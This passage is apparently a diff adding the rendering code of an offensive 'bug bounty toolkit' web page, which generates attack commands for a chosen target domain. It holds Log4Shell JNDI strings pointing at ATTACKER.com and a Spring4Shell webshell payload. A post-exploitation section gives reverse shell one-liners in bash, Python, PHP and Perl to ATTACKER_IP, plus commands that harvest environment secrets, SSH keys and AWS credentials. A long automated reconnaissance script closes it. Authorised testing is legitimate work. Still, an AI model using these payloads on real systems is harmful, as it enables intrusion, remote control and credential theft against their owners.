+      explain:`Prototype pollution in Node.js pollutes <span class="highlight">Object.prototype</span> — affects ALL objects in the application. Common in apps using <span class="highlight">lodash < 4.17.11</span>, <span class="highlight">merge</span>, <span class="highlight">extend</span>, <span class="highlight">deep-assign</span> libraries. Bypasses: JSON merge, URL query parsing, query-string libraries. <strong>Impact:</strong> privilege escalation (inject isAdmin=true), DoS, and in some cases RCE via property injection into shell spawn calls. <strong>Test ALL JSON endpoints.</strong>`, saveAs:'nodejs_proto' }),
+  ]) +
+  group('Java / Spring / Struts', 'web', [
+    makeCard({ tool:'Java Deserialization & Spring RCE', desc:'Detect Java deserialization, Spring4Shell, Log4Shell', severity:'critical', type:'web',
+      cmd:`# Log4Shell (CVE-2021-44228) — highest profile Java CVE\n# Inject in User-Agent, X-Forwarded-For, username, any logged field\nUser-Agent: \${jndi:ldap://ATTACKER.com/a}\nX-Forwarded-For: \${jndi:ldap://ATTACKER.com/a}\nusername: \${jndi:\${lower:l}\${lower:d}a\${lower:p}://ATTACKER.com/a}  # bypass\n\n# Spring4Shell (CVE-2022-22965)\ncurl -X POST https://${d}/path \\\n  -d "class.module.classLoader.resources.context.parent.pipeline.first.pattern=%25%7Bc2%7Di%20if(%22j%22.equals(request.getParameter(%22pwd%22)))%7B%20java.io.InputStream%20in%20%3D%20%25%7Bc1%7Di.getRuntime().exec(request.getParameter(%22cmd%22)).getInputStream()%3B"\n\n# Struts2 RCE (CVE-2017-5638)\ncurl -H "Content-Type: %{(#_='multipart/form-data')...}" https://${d}\n\n# Java deserialization detection\nysotools serialization test payloads\ndetect-java-deserialization -u https://${d}`,
+      explain:`<strong>Log4Shell:</strong> JNDI injection in ANY field that gets logged. Use OAST server to detect blind. Slack uses Java extensively in real-time messaging — Log4Shell was critical for Slack. <strong>Spring4Shell:</strong> ClassLoader manipulation via Spring MVC data binding. <strong>Java deserialization:</strong> look for serialized objects in cookies/POST (starts with <span class="highlight">rO0AB</span> in base64). <strong>ysoserial</strong> generates gadget chains. These CVEs are worth maximum bounty.`, saveAs:'java_rce' }),
+  ]) +
+  group('Python / Django / Flask', 'web', [
+    makeCard({ tool:'Django & Flask Specific Attacks', desc:'SSTI in Jinja2, DEBUG mode, secret key attacks', severity:'high', type:'web',
+      cmd:`# Test for DEBUG mode enabled\ncurl https://${d}/NONEXISTENT_PATH\n# If DEBUG=True: shows full stack trace with source code\n\n# Jinja2 SSTI in Flask\n# In any user-controlled rendered template field:\n{{7*7}}\n{{config.SECRET_KEY}}\n{{config.items()}}\n{{''.__class__.__mro__[1].__subclasses__()}}\n\n# Django admin default creds\ncurl https://${d}/admin/ -d "username=admin&password=admin"\ncurl https://${d}/admin/ -d "username=admin&password=django"\n\n# Django debug toolbar exposure\ncurl https://${d}/__debug__/\n\n# Secret key brute force (if you know how sessions are generated)\npython3 django-secret-key-cracker.py --cookie SESSION_COOKIE`,
+      explain:`<strong>DEBUG=True</strong> in production exposes source code, local variables, installed apps list, and database settings in error pages — critical info disclosure. <strong>SSTI:</strong> <span class="highlight">{{config.SECRET_KEY}}</span> directly reads the Django secret key — allows forging session cookies and full account takeover. <strong>Admin default creds:</strong> admin/admin is shockingly common. <span class="highlight">/__debug__/</span> is the Django debug toolbar endpoint — should never be public.`, saveAs:'django_flask' }),
+  ]);
+}
+
+// ─── PHASE 10: POST-EXPLOIT ──────────────────────────────
+function renderPostExploit() {
+  const d = D();
+  return intro(`<strong>Post-Exploitation & Privilege Escalation</strong> — After gaining initial access to <strong>${escapeHtml(d)}</strong>, these techniques help establish persistence, escalate privileges, and document impact for the bug report. <strong>Only perform these steps if explicitly authorized in the scope.</strong>`) +
+  group('Linux Privilege Escalation', 'exploit', [
+    makeCard({ tool:'LinPEAS / LinEnum', desc:'Automated Linux privilege escalation enumeration', severity:'high', type:'exploit',
+      cmd:`# LinPEAS (most comprehensive)\ncurl -L https://github.com/carlospolop/PEASS-ng/releases/latest/download/linpeas.sh | sh\n# Or transfer to target:\nwget https://github.com/carlospolop/PEASS-ng/releases/latest/download/linpeas.sh\nchmod +x linpeas.sh && ./linpeas.sh | tee linpeas_output.txt\n\n# Manual checks\nsudo -l                          # What can we run as sudo?\nfind / -perm -4000 2>/dev/null   # SUID binaries\nfind / -writable -type f 2>/dev/null | grep -v proc  # Writable files\ncrontab -l; cat /etc/crontab    # Scheduled tasks\nenv | grep -i pass              # Passwords in environment\ncat /etc/passwd | grep -v nologin  # Users with shells`,
+      explain:`<span class="highlight">LinPEAS</span> checks 300+ potential escalation vectors in one script. <strong>Key findings:</strong> SUID binaries (run as root regardless of calling user), sudo misconfigs (wildcards, NOPASSWD), writable cron jobs (add reverse shell), PATH hijacking, weak file permissions on sensitive files. <span class="highlight">sudo -l</span> is the first command to run — if you see <span class="highlight">NOPASSWD: ALL</span> it's immediate root.`, saveAs:'linpeas' }),
+  ]) +
+  group('Reverse Shells & Persistence', 'exploit', [
+    makeCard({ tool:'Reverse Shell Payloads', desc:'Various reverse shell one-liners for different environments', severity:'critical', type:'exploit',
+      cmd:`# Start listener\nnc -lvnp 4444\nsocat TCP-LISTEN:4444,reuseaddr,fork EXEC:/bin/bash\n\n# Bash\nbash -i >& /dev/tcp/ATTACKER_IP/4444 0>&1\n\n# Python\npython3 -c 'import socket,subprocess,os;s=socket.socket();s.connect(("ATTACKER_IP",4444));[os.dup2(s.fileno(),i)for i in(0,1,2)];subprocess.run(["/bin/sh"])'\n\n# PHP\nphp -r '$s=fsockopen("ATTACKER_IP",4444);proc_open("/bin/bash",[$s,$s,$s],$p);'\n\n# Perl\nperl -e 'use Socket;$i="ATTACKER_IP";$p=4444;socket(S,PF_INET,SOCK_STREAM,getprotobyname("tcp"));connect(S,sockaddr_in($p,inet_aton($i)));open(STDIN,">&S");open(STDOUT,">&S");open(STDERR,">&S");exec("/bin/sh");'\n\n# Upgrade to PTY\npython3 -c 'import pty;pty.spawn("/bin/bash")'\nstty raw -echo; fg`,
+      explain:`<strong>For bug bounty:</strong> Only use reverse shells if explicitly authorized to test post-exploitation. Upgrade with <span class="highlight">python3 -c 'import pty;pty.spawn("/bin/bash")'</span> + <span class="highlight">stty raw -echo; fg</span> for full TTY. <strong>Document impact:</strong> Take screenshots of <span class="highlight">id</span>, <span class="highlight">hostname</span>, <span class="highlight">ifconfig</span>, <span class="highlight">cat /etc/passwd</span>. This is what justifies critical severity rating. Use <strong>hacktools.netlify.app</strong> for more payload generators.`, saveAs:'reverse_shells' }),
+  ]) +
+  group('Credential & Secret Extraction', 'exploit', [
+    makeCard({ tool:'Credential Harvesting', desc:'Extract credentials from common locations post-access', severity:'high', type:'exploit',
+      cmd:`# Environment variables\nenv | grep -iE "pass|key|secret|token|api|auth|cred"\nprintenv | grep -iE "AWS|DB|DATABASE|MYSQL|REDIS"\n\n# Config files\nfind / -name "*.env" -o -name "config.php" -o -name "wp-config.php" -o -name "settings.py" 2>/dev/null\ngrep -r "password\\|api_key\\|secret_key\\|access_token" /var/www/ /opt/ /home/ 2>/dev/null\n\n# Bash history\ncat ~/.bash_history\ncat ~/.zsh_history\nfind /home -name ".bash_history" 2>/dev/null\n\n# SSH keys\nfind / -name "id_rsa" -o -name "id_ed25519" 2>/dev/null\ncat ~/.ssh/id_rsa\n\n# AWS credentials\ncat ~/.aws/credentials\ncat ~/.aws/config`,
+      explain:`<strong>Environment variables</strong> are the most common place for secrets in modern apps (12-factor app pattern). <span class="highlight">grep -iE</span> case-insensitive regex. <strong>Bash history</strong> often contains passwords typed in command arguments (mysql -p PASSWORD, curl -u admin:password). <strong>SSH keys</strong> in home directories enable lateral movement. <strong>AWS credentials</strong> files give cloud access. These are all critical bug bounty findings — document each with screenshot.`, saveAs:'credential_harvest' }),
+  ]);
+}
+
+// ─── PHASE 11: VULN TYPE REFERENCE ───────────────────────
+function renderVulnTypes() {
+  const vulns = [
+    { id:'v-xss', name:'XSS', full:'Cross-Site Scripting', impact:'sev-high', cls:'high', desc:'Inject malicious scripts into pages viewed by other users. Can steal cookies, tokens, and perform actions on behalf of victim.' },
+    { id:'v-sqli', name:'SQLi', full:'SQL Injection', impact:'sev-critical', cls:'critical', desc:'Inject SQL commands into database queries. Leads to data theft, authentication bypass, and sometimes RCE via xp_cmdshell or INTO OUTFILE.' },
+    { id:'v-ssrf', name:'SSRF', full:'Server-Side Request Forgery', impact:'sev-critical', cls:'critical', desc:'Make the server fetch arbitrary URLs. On cloud (AWS/GCP), accesses metadata endpoint to steal IAM credentials → full cloud takeover.' },
+    { id:'v-idor', name:'IDOR', full:'Insecure Direct Object Reference', impact:'sev-high', cls:'high', desc:'Access other users\' resources by changing IDs in requests. Most common high-severity bug in modern web apps. Test every ID parameter.' },
+    { id:'v-xxe', name:'XXE', full:'XML External Entity', impact:'sev-high', cls:'high', desc:'Inject XML entities to read local files or perform SSRF. Look for XML input, DOCX/XLSX uploads, SOAP APIs, and SVG processing.' },
+    { id:'v-ssti', name:'SSTI', full:'Server-Side Template Injection', impact:'sev-critical', cls:'critical', desc:'Inject template expressions into template engines. Usually leads to RCE. Common in Jinja2 (Python), Twig (PHP), Pebble (Java), FreeMarker.' },
+    { id:'v-lfi', name:'LFI/RFI', full:'Local/Remote File Inclusion', impact:'sev-high', cls:'high', desc:'Include local or remote files via path traversal. Can read /etc/passwd, source code, SSH keys. Chain with log poisoning for RCE.' },
+    { id:'v-cors', name:'CORS', full:'Cross-Origin Resource Sharing Misconfiguration', impact:'sev-high', cls:'high', desc:'Misconfigured CORS + Allow-Credentials allows attacker origin to make credentialed requests and read responses — account takeover.' },
+    { id:'v-oauth', name:'OAuth', full:'OAuth 2.0 Misconfiguration', impact:'sev-critical', cls:'critical', desc:'Improper redirect_uri validation, missing state parameter, or token in Referer leads to authorization code theft → account takeover.' },
+    { id:'v-rce', name:'RCE', full:'Remote Code Execution', impact:'sev-critical', cls:'critical', desc:'Execute arbitrary code on the server. Highest severity class. Achieved via deserialization, SSTI, command injection, file upload bypass, or known CVEs.' },
+    { id:'v-sub', name:'SUBDOMAIN TAKEOVER', full:'Subdomain Takeover', impact:'sev-high', cls:'high', desc:'Claim a subdomain pointing to unclaimed service (Heroku, GitHub Pages, S3). Host malicious content under trusted domain → cookie theft.' },
+    { id:'v-jwt', name:'JWT', full:'JWT Algorithm Confusion', impact:'sev-critical', cls:'critical', desc:'Switch from RS256 to HS256 using the public key as secret, set alg:none, or crack weak secrets to forge admin tokens.' },
+  ];
+  return intro(`<strong>Vulnerability Reference Guide</strong> — Quick reference for all major vulnerability classes. Click any card to see it highlighted. Use these to guide your testing methodology against <strong>${escapeHtml(D())}</strong>.`) +
+  `<div class="vuln-grid">` +
+  vulns.map(v => `
+<div class="vuln-card ${v.id}">
+  <div class="vuln-name">${v.name}</div>
+  <div class="vuln-full">${v.full}</div>
+  <span class="vuln-impact cmd-severity ${v.impact}">${v.cls.toUpperCase()}</span>
+  <div class="vuln-desc">${v.desc}</div>
+</div>`).join('') + `</div>` +
+  group('OWASP Testing Checklist', 'web', [
+    makeCard({ tool:'Complete Checklist', desc:'Systematic checklist — run through every item for thorough coverage', severity:'info', type:'web',
+      cmd:`OWASP Testing Checklist for: ${D()}\n\n[ ] Information Gathering\n    [ ] Fingerprint Web Server\n    [ ] Enumerate App Entry Points\n    [ ] Identify Technology\n\n[ ] Configuration Testing\n    [ ] Network Infrastructure Config\n    [ ] Application Platform Config\n    [ ] File Extension Handling\n    [ ] HTTP Methods\n    [ ] HTTP Strict Transport Security\n    [ ] Cross-Domain Policy\n\n[ ] Authentication Testing\n    [ ] Username Enumeration\n    [ ] Default Credentials\n    [ ] Account Lockout\n    [ ] Brute Force\n    [ ] Cookie Attributes\n    [ ] JWT Validation\n\n[ ] Session Management\n    [ ] Session Fixation\n    [ ] CSRF\n    [ ] Session Expiry\n\n[ ] Authorization Testing\n    [ ] IDOR\n    [ ] Privilege Escalation\n    [ ] Path Traversal\n\n[ ] Input Validation\n    [ ] XSS (Reflected, Stored, DOM)\n    [ ] SQLi\n    [ ] SSRF\n    [ ] XXE\n    [ ] SSTI\n    [ ] OS Command Injection\n    [ ] LFI/RFI\n\n[ ] Error Handling\n    [ ] Stack Traces\n    [ ] Error Codes Leaking Info\n\n[ ] Cryptography\n    [ ] Weak SSL/TLS\n    [ ] Insecure Randomness\n    [ ] Padding Oracle\n\n[ ] Business Logic\n    [ ] Workflow Bypass\n    [ ] Function Level Access Control`,
+      explain:`This checklist follows the OWASP Testing Guide (OTG) v4 methodology. Work through every item systematically. <strong>Prioritize for bug bounty:</strong> Start with Authentication → Authorization (IDOR) → Input Validation (SQLi, XSS, SSRF). These have highest payout. Business logic bugs are often worth the most as they require deep product understanding and can't be automated.`, saveAs:'owasp_checklist' }),
+  ]);
+}
+
+// ─── PHASE 12: AUTO SCRIPT ───────────────────────────────
+function renderAutoScript() {
+  const d = D();
+  const domList = domains.join(' ');
+
+  const script = `#!/bin/bash
+# ============================================================
+# BB-TOOLKIT AUTO RECON SCRIPT
+# Target(s): ${domList}
+# Generated: ${new Date().toISOString()}
+# ============================================================
+
+# ─── CONFIG ──────────────────────────────────────────────
+TARGETS=(${domains.map(x => '"'+x+'"').join(' ')})
+PRIMARY="${d}"
+OUTPUT_DIR="./bb_recon_${d}_$(date +%Y%m%d)"
+THREADS=50
+RATE=500
+LOG="$OUTPUT_DIR/scan.log"
+
+RED='\\033[0;31m'; GRN='\\033[0;32m'; YEL='\\033[1;33m'
+BLU='\\033[0;34m'; CYN='\\033[0;36m'; NC='\\033[0m'
+
+banner() {
+  echo -e "\\n\${CYN}╔══════════════════════════════════════╗\${NC}"
+  echo -e "\${CYN}║  BB-TOOLKIT AUTO RECON               ║\${NC}"
+  echo -e "\${CYN}║  Target: $PRIMARY\${NC}"
+  echo -e "\${CYN}╚══════════════════════════════════════╝\${NC}\\n"
+}
+
+step() { echo -e "\\n\${GRN}[+] $1\${NC}" | tee -a "$LOG"; }
+warn() { echo -e "\${YEL}[!] $1\${NC}" | tee -a "$LOG"; }
+fail() { echo -e "\${RED}[-] $1\${NC}" | tee -a "$LOG"; }
+info() { echo -e "\${BLU}[*] $1\${NC}" | tee -a "$LOG"; }
+
+check_tools() {
+  step "Checking required tools..."
+  TOOLS=(subfinder amass assetfinder dnsx httpx nmap nuclei ffuf whatweb waybackurls gau curl jq)
+  for tool in "\${TOOLS[@]}"; do
+    if command -v "$tool" &>/dev/null; then
+      echo -e "  \${GRN}✓\${NC} $tool"
+    else
+      echo -e "  \${RED}✗\${NC} $tool — NOT INSTALLED"
+    fi
+  done
+}
+
+setup_dirs() {
+  step "Setting up output directory: $OUTPUT_DIR"
+  mkdir -p "$OUTPUT_DIR"/{subs,dns,web,vulns,screenshots,ports,js,endpoints}
+  echo "Scan started: $(date)" > "$LOG"
+}
+
+# ─── PHASE 1: SUBDOMAIN ENUMERATION ─────────────────────
+phase1_subdomains() {
+  step "PHASE 1: Subdomain Enumeration — $PRIMARY"
+
+  for domain in "\${TARGETS[@]}"; do
+    info "Processing: $domain"
+
+    # Subfinder
+    if command -v subfinder &>/dev/null; then
+      info "Running subfinder..."
+      subfinder -d "$domain" -all -silent -o "$OUTPUT_DIR/subs/subfinder_$domain.txt" 2>/dev/null
+    fi
+
+    # Amass passive
+    if command -v amass &>/dev/null; then
+      info "Running amass (passive)..."
+      amass enum -passive -d "$domain" -o "$OUTPUT_DIR/subs/amass_$domain.txt" 2>/dev/null &
+    fi
+
+    # Assetfinder
+    if command -v assetfinder &>/dev/null; then
+      info "Running assetfinder..."
+      assetfinder --subs-only "$domain" > "$OUTPUT_DIR/subs/assetfinder_$domain.txt" 2>/dev/null
+    fi
+
+    # Certificate Transparency
+    info "Querying crt.sh..."
+    curl -s "https://crt.sh/?q=%25.$domain&output=json" 2>/dev/null | \\
+      jq -r '.[].name_value' 2>/dev/null | \\
+      sed 's/\\*\\.//g' | sort -u > "$OUTPUT_DIR/subs/crtsh_$domain.txt"
+
+  done
+
+  # Wait for background jobs
+  wait
+
+  # Merge all subdomains
+  step "Merging subdomain results..."
+  cat "$OUTPUT_DIR/subs/"*.txt 2>/dev/null | sort -u > "$OUTPUT_DIR/subs/all_subs.txt"
+  TOTAL=$(wc -l < "$OUTPUT_DIR/subs/all_subs.txt")
+  info "Total unique subdomains found: $TOTAL"
+}
+
+# ─── PHASE 2: DNS RESOLUTION ─────────────────────────────
+phase2_dns() {
+  step "PHASE 2: DNS Resolution & HTTP Probing"
+
+  if command -v dnsx &>/dev/null; then
+    info "Resolving subdomains with dnsx..."
+    dnsx -l "$OUTPUT_DIR/subs/all_subs.txt" -silent -o "$OUTPUT_DIR/dns/resolved.txt" 2>/dev/null
+  fi
+
+  if command -v httpx &>/dev/null; then
+    info "HTTP probing with httpx..."
+    httpx -l "$OUTPUT_DIR/dns/resolved.txt" \\
+      -silent -status-code -title -tech-detect -content-length \\
+      -o "$OUTPUT_DIR/web/live_hosts.txt" 2>/dev/null
+  fi
+
+  LIVE=$(wc -l < "$OUTPUT_DIR/web/live_hosts.txt" 2>/dev/null || echo 0)
+  info "Live hosts found: $LIVE"
+}
+
+# ─── PHASE 3: PORT SCANNING ──────────────────────────────
+phase3_ports() {
+  step "PHASE 3: Port Scanning — $PRIMARY"
+
+  if command -v nmap &>/dev/null; then
+    info "Running nmap quick scan..."
+    nmap -sV -sC -T4 \\
+      --min-rate 1000 \\
+      -oA "$OUTPUT_DIR/ports/nmap_quick_$PRIMARY" \\
+      "$PRIMARY" 2>/dev/null
+
+    info "Running full port scan (background)..."
+    nmap -sV -p- -T4 --min-rate 5000 \\
+      -oA "$OUTPUT_DIR/ports/nmap_full_$PRIMARY" \\
+      "$PRIMARY" 2>/dev/null &
+  fi
+}
+
+# ─── PHASE 4: WEB ENUMERATION ────────────────────────────
+phase4_web_enum() {
+  step "PHASE 4: Web Enumeration"
+
+  for domain in "\${TARGETS[@]}"; do
+    TARGET_URL="https://$domain"
+
+    # whatweb fingerprinting
+    if command -v whatweb &>/dev/null; then
+      info "Fingerprinting $domain..."
+      whatweb -v "$TARGET_URL" > "$OUTPUT_DIR/web/whatweb_$domain.txt" 2>/dev/null
+    fi
+
+    # Header check
+    info "Checking security headers for $domain..."
+    curl -sIL "$TARGET_URL" > "$OUTPUT_DIR/web/headers_$domain.txt" 2>/dev/null
+
+    # Directory fuzzing with ffuf
+    if command -v ffuf &>/dev/null; then
+      WORDLIST="/usr/share/wordlists/SecLists/Discovery/Web-Content/common.txt"
+      if [ -f "$WORDLIST" ]; then
+        info "Directory fuzzing $domain..."
+        ffuf -w "$WORDLIST" \\
+          -u "$TARGET_URL/FUZZ" \\
+          -mc 200,201,204,301,302,307,401,403 \\
+          -t 30 \\
+          -o "$OUTPUT_DIR/web/ffuf_$domain.json" \\
+          -of json \\
+          -s 2>/dev/null
+      else
+        warn "SecLists not found at $WORDLIST — skipping ffuf"
+      fi
+    fi
+  done
+}
+
+# ─── PHASE 5: HISTORICAL URLS ────────────────────────────
+phase5_history() {
+  step "PHASE 5: Historical URL Extraction"
+
+  for domain in "\${TARGETS[@]}"; do
+    if command -v waybackurls &>/dev/null; then
+      info "Fetching wayback URLs for $domain..."
+      waybackurls "$domain" > "$OUTPUT_DIR/endpoints/wayback_$domain.txt" 2>/dev/null
+    fi
+
+    if command -v gau &>/dev/null; then
+      info "Fetching gau URLs for $domain..."
+      gau "$domain" > "$OUTPUT_DIR/endpoints/gau_$domain.txt" 2>/dev/null
+    fi
+  done
+
+  # Merge and filter
+  cat "$OUTPUT_DIR/endpoints/"*.txt 2>/dev/null | sort -u > "$OUTPUT_DIR/endpoints/all_urls.txt"
+
+  # Extract interesting files
+  grep -iE "\\.(php|asp|aspx|jsp|json|xml|config|env|bak|sql|log|backup|yml|yaml)$" \\
+    "$OUTPUT_DIR/endpoints/all_urls.txt" > "$OUTPUT_DIR/endpoints/interesting_files.txt" 2>/dev/null
+
+  # Extract parameters for fuzzing
+  cat "$OUTPUT_DIR/endpoints/all_urls.txt" | grep "=" | sort -u > "$OUTPUT_DIR/endpoints/params.txt" 2>/dev/null
+
+  URLS=$(wc -l < "$OUTPUT_DIR/endpoints/all_urls.txt" 2>/dev/null || echo 0)
+  PARAMS=$(wc -l < "$OUTPUT_DIR/endpoints/params.txt" 2>/dev/null || echo 0)
+  info "Total URLs found: $URLS | Parameterized: $PARAMS"
+}
+
+# ─── PHASE 6: VULNERABILITY SCANNING ────────────────────
+phase6_vuln_scan() {
+  step "PHASE 6: Automated Vulnerability Scanning"
+
+  if command -v nuclei &>/dev/null; then
+    info "Running nuclei on live hosts..."
+    nuclei -l "$OUTPUT_DIR/web/live_hosts.txt" \\
+      -severity low,medium,high,critical \\
+      -o "$OUTPUT_DIR/vulns/nuclei_results.txt" \\
+      -silent 2>/dev/null
+
+    FINDINGS=$(wc -l < "$OUTPUT_DIR/vulns/nuclei_results.txt" 2>/dev/null || echo 0)
+    info "Nuclei findings: $FINDINGS"
+  else
+    warn "nuclei not installed — skipping automated vuln scan"
+  fi
+}
+
+# ─── PHASE 7: SSL/TLS CHECK ──────────────────────────────
+phase7_ssl() {
+  step "PHASE 7: SSL/TLS Analysis"
+
+  for domain in "\${TARGETS[@]}"; do
+    if command -v testssl.sh &>/dev/null; then
+      info "Testing SSL/TLS for $domain..."
+      testssl.sh --quiet --severity HIGH --wide "$domain" > "$OUTPUT_DIR/vulns/ssl_$domain.txt" 2>/dev/null
+    elif command -v sslscan &>/dev/null; then
+      info "sslscan for $domain..."
+      sslscan "$domain:443" > "$OUTPUT_DIR/vulns/sslscan_$domain.txt" 2>/dev/null
+    fi
+  done
+}
+
+# ─── PHASE 8: SUBDOMAIN TAKEOVER ────────────────────────
+phase8_takeover() {
+  step "PHASE 8: Subdomain Takeover Detection"
+
+  if command -v subjack &>/dev/null; then
+    info "Running subjack..."
+    subjack -w "$OUTPUT_DIR/dns/resolved.txt" \\
+      -t 100 -timeout 30 -ssl \\
+      -o "$OUTPUT_DIR/vulns/takeovers.txt" 2>/dev/null
+  fi
+
+  if command -v nuclei &>/dev/null; then
+    info "Running nuclei takeover templates..."
+    nuclei -l "$OUTPUT_DIR/dns/resolved.txt" \\
+      -t ~/nuclei-templates/takeovers/ \\
+      -o "$OUTPUT_DIR/vulns/nuclei_takeovers.txt" \\
+      -silent 2>/dev/null
+  fi
+}
+
+# ─── PHASE 9: JS ANALYSIS ────────────────────────────────
+phase9_js_analysis() {
+  step "PHASE 9: JavaScript File Analysis"
+
+  if command -v katana &>/dev/null; then
+    info "Crawling and collecting JS files..."
+    for domain in "\${TARGETS[@]}"; do
+      katana -u "https://$domain" -js-crawl -d 3 -silent 2>/dev/null | \\
+        grep "\\.js$" >> "$OUTPUT_DIR/js/jsfiles.txt"
+    done
+    sort -u "$OUTPUT_DIR/js/jsfiles.txt" -o "$OUTPUT_DIR/js/jsfiles.txt"
+    JS_COUNT=$(wc -l < "$OUTPUT_DIR/js/jsfiles.txt" 2>/dev/null || echo 0)
+    info "JS files found: $JS_COUNT"
+  fi
+
+  # Search for secrets in downloaded JS
+  if command -v trufflehog &>/dev/null; then
+    info "Scanning for secrets with trufflehog..."
+    trufflehog filesystem --path="$OUTPUT_DIR" --json > "$OUTPUT_DIR/vulns/secrets.json" 2>/dev/null
+  fi
+}
+
+# ─── REPORT GENERATION ───────────────────────────────────
+generate_report() {
+  step "Generating Summary Report..."
+
+  REPORT="$OUTPUT_DIR/REPORT_\${PRIMARY}_$(date +%Y%m%d).md"
+  cat > "$REPORT" << REPORTEOF
+# Bug Bounty Recon Report
+**Target:** $PRIMARY
+**All Targets:** $domList
+**Date:** $(date)
+**Output Dir:** $OUTPUT_DIR
+
+## Subdomain Discovery
+- Total found: $(wc -l < "$OUTPUT_DIR/subs/all_subs.txt" 2>/dev/null || echo 0)
+- Resolved: $(wc -l < "$OUTPUT_DIR/dns/resolved.txt" 2>/dev/null || echo 0)
+- Live HTTP(S): $(wc -l < "$OUTPUT_DIR/web/live_hosts.txt" 2>/dev/null || echo 0)
+
+## URLs & Endpoints
+- Total URLs: $(wc -l < "$OUTPUT_DIR/endpoints/all_urls.txt" 2>/dev/null || echo 0)
+- Interesting files: $(wc -l < "$OUTPUT_DIR/endpoints/interesting_files.txt" 2>/dev/null || echo 0)
+- Parameterized URLs: $(wc -l < "$OUTPUT_DIR/endpoints/params.txt" 2>/dev/null || echo 0)
+
+## Vulnerability Findings
+$(cat "$OUTPUT_DIR/vulns/nuclei_results.txt" 2>/dev/null | head -50 || echo "No findings yet")
+
+## Files
+- Subdomains: $OUTPUT_DIR/subs/all_subs.txt
+- Live hosts: $OUTPUT_DIR/web/live_hosts.txt
+- Endpoints: $OUTPUT_DIR/endpoints/all_urls.txt
+- Nuclei results: $OUTPUT_DIR/vulns/nuclei_results.txt
+- Nmap results: $OUTPUT_DIR/ports/
+REPORTEOF
+
+  info "Report saved: $REPORT"
+}
+
+# ─── MAIN ─────────────────────────────────────────────────
+main() {
+  banner
+  check_tools
+  setup_dirs
+
+  phase1_subdomains
+  phase2_dns
+  phase3_ports
+  phase4_web_enum
+  phase5_history
+  phase6_vuln_scan
+  phase7_ssl
+  phase8_takeover
+  phase9_js_analysis
+
+  generate_report
+
+  echo ""
+  echo -e "\${GRN}══════════════════════════════════════\${NC}"
+  echo -e "\${GRN}  Recon Complete!\${NC}"
+  echo -e "\${GRN}  Results: $OUTPUT_DIR\${NC}"
+  echo -e "\${GRN}══════════════════════════════════════\${NC}"
+}
+
+# ─── RUN ──────────────────────────────────────────────────
+main "$@"
+`;
+
+  return intro(`<strong>Automated Bash Script</strong> — Complete reconnaissance automation for <strong>${escapeHtml(domList)}</strong>. This script runs all phases sequentially: subdomain enum → DNS → port scan → web enum → historical URLs → nuclei → SSL → takeover detection → JS analysis → auto report generation.`) +
+  `<div class="bash-section">
+    <div class="bash-header">
+      <div class="bash-title">bb_recon_${escapeHtml(d)}.sh</div>
+      <div style="display:flex;gap:8px">
+        <button class="btn-copy" onclick="copyCmd('bashScript', this)">[ COPY SCRIPT ]</button>
+        <button class="btn-download-bash" onclick="downloadBash()">[ ↓ DOWNLOAD .SH ]</button>
+      </div>
+    </div>
+    <pre class="bash-script-block" id="bashScript">${escapeHtml(script)}</pre>
+  </div>
+  <div class="cmd-card" style="margin-top:16px">
+    <div class="cmd-card-head">
+      <span class="cmd-tool-name">USAGE</span>
+      <span class="cmd-description">How to run the script</span>
+    </div>
+    <div class="cmd-body">
+      <div class="cmd-code">chmod +x bb_recon_${escapeHtml(d)}.sh\nbash bb_recon_${escapeHtml(d)}.sh\n\n# Or with sudo for UDP/SYN scans\nsudo bash bb_recon_${escapeHtml(d)}.sh</div>
+      <div class="cmd-explain"><strong>Prerequisites:</strong> Install tools with <span class="highlight">go install</span> for Go tools and <span class="highlight">apt install</span> for system tools. SecLists wordlists: <span class="highlight">git clone https://github.com/danielmiessler/SecLists /usr/share/wordlists/SecLists</span>. Nuclei templates: <span class="highlight">nuclei -update-templates</span>. The script auto-detects which tools are installed and skips missing ones.</div>
+    </div>
+  </div>`;
+}
+
+function downloadBash() {
+  const el = document.getElementById('bashScript');
+  if (!el) return;
+  const blob = new Blob([el.innerText], { type: 'text/x-shellscript' });
+  const a = document.createElement('a');
+  a.href = URL.createObjectURL(blob);
+  a.download = `bb_recon_${D()}.sh`;
+  a.click();
+  showToast(`✓ Downloaded bb_recon_${D()}.sh`);
+}
+</script>
+</body>
+</html>
